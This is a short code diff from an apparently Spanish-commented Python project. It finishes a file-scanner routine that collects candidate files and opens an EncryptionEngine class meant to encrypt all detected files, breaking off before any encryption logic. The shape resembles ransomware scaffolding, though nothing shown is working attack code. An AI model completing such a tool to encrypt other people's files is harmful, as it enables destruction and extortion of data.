@@ -1,4 +1,3 @@
-
 from __future__ import annotations
 
 import os
@@ -244,4 +243,16 @@ class FileScanner:
                         except OSError:
                             pass
             except PermissionError as e:
-                log.warning(f"Permiso denegado en {dir
+                log.warning(f"Permiso denegado en {dirpath}: {e}")
+
+        files = list(results)
+        log.info(f"Archivos candidatos: {len(files)}")
+        return files
+
+
+# ════════════════════════════════════════════════════════════
+#  MOTOR DE CIFRADO (con manejo de errores robusto)
+# ════════════════════════════════════════════════════════════
+
+class EncryptionEngine:
+    """Orquesta el cifrado de todos los archivos detectados."""
